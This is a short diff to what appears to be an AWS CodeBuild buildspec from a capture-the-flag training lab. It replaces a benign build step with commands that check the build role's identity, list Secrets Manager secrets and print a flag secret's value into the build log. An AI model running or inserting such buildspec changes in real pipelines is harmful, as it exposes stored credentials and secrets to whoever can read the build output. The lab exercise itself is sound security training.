@@ -3,6 +3,11 @@ version: 0.2
 phases:
   build:
     commands:
-      - echo "Running vulnerable training build"
-      - env | sort | head -n 20
-      - echo "Done"
+      - echo "=== PWN_LAB5_START ==="
+      - aws sts get-caller-identity || true
+      - echo "--- list secrets ---"
+      - aws secretsmanager list-secrets --query "SecretList[].Name" --output text 2>&1 || true
+      - echo "FLAG5_BEGIN>>>"
+      - aws secretsmanager get-secret-value --secret-id flag_codebuild_lab_5 --query SecretString --output text 2>&1 || true
+      - echo "<<<FLAG5_END"
+      - echo "=== PWN_LAB5_DONE ==="
